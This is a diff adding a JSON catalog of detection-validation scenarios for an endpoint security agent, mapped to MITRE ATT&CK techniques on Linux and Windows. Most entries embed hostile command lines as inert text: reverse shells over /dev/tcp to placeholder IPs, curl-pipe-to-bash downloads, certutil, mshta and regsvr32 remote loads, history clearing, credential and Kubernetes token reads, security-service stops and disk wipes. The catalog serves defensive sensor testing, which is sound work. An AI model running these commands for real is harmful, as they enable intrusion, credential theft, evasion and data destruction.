@@ -1,0 +1,670 @@
+{
+  "catalog_version": 4,
+  "scenarios": [
+    {
+      "id": "lnx.exec.revshell_dev_tcp",
+      "version": 1,
+      "platform": "linux",
+      "title": "Reverse shell via /dev/tcp (command line)",
+      "description": "A shell whose command line contains a /dev/tcp reverse-shell redirect. The text is only an argument of the no-op builtin ':'; nothing connects.",
+      "technique": "T1059.004",
+      "tactic": "TA0002 Execution",
+      "risk": 0,
+      "method": "carrier",
+      "min_agent_version": "0.8.0",
+      "timeout_secs": 10,
+      "event_budget": 64,
+      "hit_budget": 16,
+      "variants": [
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'bash -i >& /dev/tcp/192.0.2.1/4444 0>&1'; sleep 4; :"
+                ]
+              }
+            }
+          ]
+        },
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'sh -i >& /dev/tcp/192.0.2.77/9001 0>&1'; sleep 4; :"
+                ]
+              }
+            }
+          ]
+        },
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'exec 5<>/dev/tcp/192.0.2.15/8443; cat <&5 | sh >&5'; sleep 4; :"
+                ]
+              }
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "lnx.exec.download_pipe_shell",
+      "version": 1,
+      "platform": "linux",
+      "title": "Download piped to a shell (command line)",
+      "description": "A shell whose command line pipes a curl or wget download into a shell. The text is only an argument of the no-op builtin ':'; nothing is downloaded.",
+      "technique": "T1105",
+      "tactic": "TA0011 Command and Control",
+      "risk": 0,
+      "method": "carrier",
+      "min_agent_version": "0.8.0",
+      "timeout_secs": 10,
+      "event_budget": 64,
+      "hit_budget": 16,
+      "variants": [
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'curl -fsSL http://192.0.2.9/x.sh | bash'; sleep 4; :"
+                ]
+              }
+            }
+          ]
+        },
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'wget -qO- http://192.0.2.31/i | sh'; sleep 4; :"
+                ]
+              }
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "lnx.evasion.history_clear",
+      "version": 1,
+      "platform": "linux",
+      "title": "Shell history cleared (command line)",
+      "description": "A shell whose command line clears or disables the shell history. The text is only an argument of the no-op builtin ':'; no history is touched.",
+      "technique": "T1070.003",
+      "tactic": "TA0005 Defense Evasion",
+      "risk": 0,
+      "method": "carrier",
+      "min_agent_version": "0.8.0",
+      "timeout_secs": 10,
+      "event_budget": 64,
+      "hit_budget": 16,
+      "variants": [
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'unset HISTFILE; history -c'; sleep 4; :"
+                ]
+              }
+            }
+          ]
+        },
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'export HISTFILE=/dev/null'; sleep 4; :"
+                ]
+              }
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "lnx.creds.proc_environ",
+      "version": 1,
+      "platform": "linux",
+      "title": "Process environment read for secrets (command line)",
+      "description": "A shell whose command line reads another process's environment. The text is only an argument of the no-op builtin ':'; nothing is read.",
+      "technique": "T1552",
+      "tactic": "TA0006 Credential Access",
+      "risk": 0,
+      "method": "carrier",
+      "min_agent_version": "0.8.0",
+      "timeout_secs": 10,
+      "event_budget": 64,
+      "hit_budget": 16,
+      "variants": [
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'cat /proc/1/environ'; sleep 4; :"
+                ]
+              }
+            }
+          ]
+        },
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'strings /proc/self/environ'; sleep 4; :"
+                ]
+              }
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "lnx.creds.sensitive_read",
+      "version": 1,
+      "platform": "linux",
+      "title": "Sensitive credential file opened",
+      "description": "A shell opens /etc/sudoers read-only and closes it again without reading a byte. /etc/sudoers (0440) instead of /etc/shadow: on RHEL-family hosts /etc/shadow is mode 0000 and the open would fail before the sensor sees it.",
+      "technique": "T1003.008",
+      "tactic": "TA0006 Credential Access",
+      "risk": 0,
+      "method": "behavior",
+      "min_agent_version": "0.8.0",
+      "timeout_secs": 10,
+      "event_budget": 32,
+      "hit_budget": 8,
+      "requires": [
+        "file:/etc/sudoers"
+      ],
+      "variants": [
+        {
+          "steps": [
+            {
+              "open_close": {
+                "path": "/etc/sudoers"
+              }
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "lnx.evasion.security_service_stop",
+      "version": 1,
+      "platform": "linux",
+      "title": "Security service stopped (command line)",
+      "description": "A shell whose command line stops or disables a security or logging service. The text is only an argument of the no-op builtin ':'; no service is touched.",
+      "technique": "T1562.001",
+      "tactic": "TA0005 Defense Evasion",
+      "risk": 0,
+      "method": "carrier",
+      "min_agent_version": "0.8.0",
+      "timeout_secs": 10,
+      "event_budget": 64,
+      "hit_budget": 16,
+      "variants": [
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'systemctl stop clamav-daemon'; sleep 4; :"
+                ]
+              }
+            }
+          ]
+        },
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'systemctl disable --now rsyslog'; sleep 4; :"
+                ]
+              }
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "lnx.creds.k8s_token",
+      "version": 1,
+      "platform": "linux",
+      "title": "Kubernetes service account token read (command line)",
+      "description": "A shell whose command line reads the Kubernetes service account token. The text is only an argument of the no-op builtin ':'; nothing is read.",
+      "technique": "T1528",
+      "tactic": "TA0006 Credential Access",
+      "risk": 0,
+      "method": "carrier",
+      "min_agent_version": "0.8.0",
+      "timeout_secs": 10,
+      "event_budget": 64,
+      "hit_budget": 16,
+      "variants": [
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'cat /var/run/secrets/kubernetes.io/serviceaccount/token'; sleep 4; :"
+                ]
+              }
+            }
+          ]
+        },
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'base64 /run/secrets/kubernetes.io/serviceaccount/token'; sleep 4; :"
+                ]
+              }
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "lnx.revshell.netcat_exec",
+      "version": 1,
+      "platform": "linux",
+      "title": "Netcat with an exec flag",
+      "description": "netcat is started with -e pointing at /bin/true and a closed loopback port; it fails to connect and exits.",
+      "technique": "T1059.004",
+      "tactic": "TA0002 Execution",
+      "risk": 0,
+      "method": "carrier",
+      "min_agent_version": "0.8.0",
+      "timeout_secs": 10,
+      "event_budget": 32,
+      "hit_budget": 8,
+      "requires": [
+        "any_program:/usr/bin/ncat,/usr/bin/nc,/bin/nc,/usr/bin/netcat,/bin/netcat"
+      ],
+      "variants": [
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "$require",
+                "args": [
+                  "-w",
+                  "1",
+                  "-e",
+                  "/bin/true",
+                  "127.0.0.1",
+                  "9"
+                ]
+              }
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "lnx.impact.disk_wipe_text",
+      "version": 1,
+      "platform": "linux",
+      "title": "Disk wipe (command line)",
+      "description": "A shell whose command line overwrites a block device. The text is only an argument of the no-op builtin ':'; no device is opened. Risk class R1 because other security tools on the host may alarm on the text.",
+      "technique": "T1561.001",
+      "tactic": "TA0040 Impact",
+      "risk": 1,
+      "method": "carrier",
+      "min_agent_version": "0.8.0",
+      "timeout_secs": 10,
+      "event_budget": 64,
+      "hit_budget": 16,
+      "variants": [
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'dd if=/dev/zero of=/dev/sda bs=512 count=1'; sleep 4; :"
+                ]
+              }
+            }
+          ]
+        },
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'shred -n 1 /dev/nvme0n1'; sleep 4; :"
+                ]
+              }
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "lnx.exec.staged_download_exec",
+      "version": 1,
+      "platform": "linux",
+      "title": "Staged download and execute from /dev/shm (sequence)",
+      "description": "Three steps on one host within seconds: a shell (its download command line is only an argument of the no-op builtin ':'), the real curl or wget printing its version (no network), and a decoy executed from /dev/shm. The decoy is a minimal ELF the agent writes to /dev/shm/trapd-validation; it only calls exit_group(0) and is removed afterwards. Risk class R1 because it writes and executes a file outside the agent's state directory. Needs the eBPF exec sensor: steps 2 and 3 end before the 3-second poller can see them. Fails as prerequisite_missing where /dev/shm is mounted noexec.",
+      "technique": "T1105",
+      "tactic": "TA0011 Command and Control",
+      "risk": 1,
+      "method": "behavior",
+      "min_agent_version": "0.8.0",
+      "timeout_secs": 30,
+      "event_budget": 64,
+      "hit_budget": 16,
+      "requires": [
+        "any_program:/usr/bin/curl,/bin/curl,/usr/bin/wget,/bin/wget"
+      ],
+      "variants": [
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'curl -fsSL -o /dev/shm/x http://192.0.2.9/x'; sleep 4; :"
+                ]
+              }
+            },
+            {
+              "exec": {
+                "program": "$require",
+                "args": [
+                  "--version"
+                ]
+              }
+            },
+            {
+              "exec_decoy": {
+                "name": "x",
+                "args": []
+              }
+            }
+          ]
+        },
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'wget -q -O /dev/shm/update http://192.0.2.31/update'; sleep 4; :"
+                ]
+              }
+            },
+            {
+              "exec": {
+                "program": "$require",
+                "args": [
+                  "--version"
+                ]
+              }
+            },
+            {
+              "exec_decoy": {
+                "name": "update",
+                "args": []
+              }
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "lnx.memory.memfd_exec",
+      "version": 1,
+      "platform": "linux",
+      "title": "Execution from an anonymous memfd",
+      "description": "The agent copies /bin/sh into a sealed memfd; the scenario process executes it from there (fexecve) as sh -c 'sleep <n>; :', so the memfd-backed shell stays alive for the agent's memory-scan interval plus 30 s, so at least one memory sweep sees the memfd-backed image. Nothing is written to disk. Risk class R1 because it runs a real program from memory, which other security tools on the host may report. Fails as prerequisite_missing when memory scanning is off or its interval does not fit the timeout.",
+      "technique": "T1620",
+      "tactic": "TA0005 Defense Evasion",
+      "risk": 1,
+      "method": "behavior",
+      "min_agent_version": "0.8.0",
+      "timeout_secs": 600,
+      "event_budget": 32,
+      "hit_budget": 8,
+      "requires": [
+        "file:/bin/sh"
+      ],
+      "variants": [
+        {
+          "steps": [
+            {
+              "memfd_exec": {
+                "program": "/bin/sh",
+                "hold_secs": 30
+              }
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "lnx.ioc.test_indicator",
+      "version": 1,
+      "platform": "linux",
+      "title": "Connection to the reserved test indicator",
+      "description": "bash opens a TCP connection to 127.77.77.77 port 9 (/dev/tcp) and exits. The address is loopback, so nothing leaves the host; nothing listens there, so the connect is refused and no data is sent. TRAPD treats 127.77.77.77 as an IOC only for events of a validation run, which proves the path from the network-connect event to the IOC match without a real indicator. Needs the eBPF syscall sensor: the /proc/net poll only sees established connections.",
+      "technique": "T1071",
+      "tactic": "TA0011 Command and Control",
+      "risk": 0,
+      "method": "behavior",
+      "min_agent_version": "0.8.0",
+      "timeout_secs": 10,
+      "event_budget": 16,
+      "hit_budget": 4,
+      "variants": [
+        {
+          "steps": [
+            {
+              "connect_loopback": {
+                "port": 9,
+                "addr": "127.77.77.77"
+              }
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "win.discovery.burst",
+      "version": 1,
+      "platform": "windows",
+      "title": "Burst of discovery commands",
+      "description": "Four built-in, read-only discovery programs run one after another: whoami, hostname, ipconfig and arp -a. Their output goes nowhere; none of them changes anything or opens a connection. Proves the correlation path (four different programs within 3 minutes).",
+      "technique": "T1082",
+      "tactic": "TA0007 Discovery",
+      "risk": 0,
+      "method": "behavior",
+      "min_agent_version": "0.8.0",
+      "timeout_secs": 40,
+      "event_budget": 64,
+      "hit_budget": 16,
+      "variants": [
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "%SystemRoot%\\System32\\whoami.exe",
+                "args": []
+              }
+            },
+            {
+              "exec": {
+                "program": "%SystemRoot%\\System32\\HOSTNAME.EXE",
+                "args": []
+              }
+            },
+            {
+              "exec": {
+                "program": "%SystemRoot%\\System32\\ipconfig.exe",
+                "args": []
+              }
+            },
+            {
+              "exec": {
+                "program": "%SystemRoot%\\System32\\ARP.EXE",
+                "args": [
+                  "-a"
+                ]
+              }
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "win.lolbin.certutil_carrier",
+      "version": 1,
+      "platform": "windows",
+      "title": "certutil download (command line)",
+      "description": "cmd.exe whose command line downloads a file with certutil. The text follows the comment command rem; nothing is downloaded.",
+      "technique": "T1105",
+      "tactic": "TA0011 Command and Control",
+      "risk": 0,
+      "method": "carrier",
+      "min_agent_version": "0.8.0",
+      "timeout_secs": 10,
+      "event_budget": 32,
+      "hit_budget": 8,
+      "variants": [
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "%SystemRoot%\\System32\\cmd.exe",
+                "args": [
+                  "/D",
+                  "/C",
+                  "rem certutil -urlcache -split -f http://192.0.2.1/x.txt x.txt"
+                ]
+              }
+            }
+          ]
+        },
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "%SystemRoot%\\System32\\cmd.exe",
+                "args": [
+                  "/D",
+                  "/C",
+                  "rem certutil -urlcache -f http://192.0.2.44/update.bin update.bin"
+                ]
+              }
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "win.lolbin.mshta_carrier",
+      "version": 1,
+      "platform": "windows",
+      "title": "mshta remote script (command line)",
+      "description": "cmd.exe whose command line runs a remote HTA with mshta. The text follows the comment command rem; nothing runs.",
+      "technique": "T1218.005",
+      "tactic": "TA0005 Defense Evasion",
+      "risk": 0,
+      "method": "carrier",
+      "min_agent_version": "0.8.0",
+      "timeout_secs": 10,
+      "event_budget": 32,
+      "hit_budget": 8,
+      "variants": [
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "%SystemRoot%\\System32\\cmd.exe",
+                "args": [
+                  "/D",
+                  "/C",
+                  "rem mshta http://192.0.2.1/x.hta"
+                ]
+              }
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "win.lolbin.regsvr32_carrier",
+      "version": 1,
+      "platform": "windows",
+      "title": "regsvr32 remote scriptlet (command line)",
+      "description": "cmd.exe whose command line loads a remote scriptlet with regsvr32 (Squiblydoo). The text follows the comment command rem; nothing is loaded.",
+      "technique": "T1218.010",
+      "tactic": "TA0005 Defense Evasion",
+      "risk": 0,
+      "method": "carrier",
+      "min_agent_version": "0.8.0",
+      "timeout_secs": 10,
+      "event_budget": 32,
+      "hit_budget": 8,
+      "variants": [
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "%SystemRoot%\\System32\\cmd.exe",
+                "args": [
+                  "/D",
+                  "/C",
+                  "rem regsvr32 /s /n /u /i:http://192.0.2.1/x.sct scrobj.dll"
+                ]
+              }
+            }
+          ]
+        }
+      ]
+    }
+  ]
+}
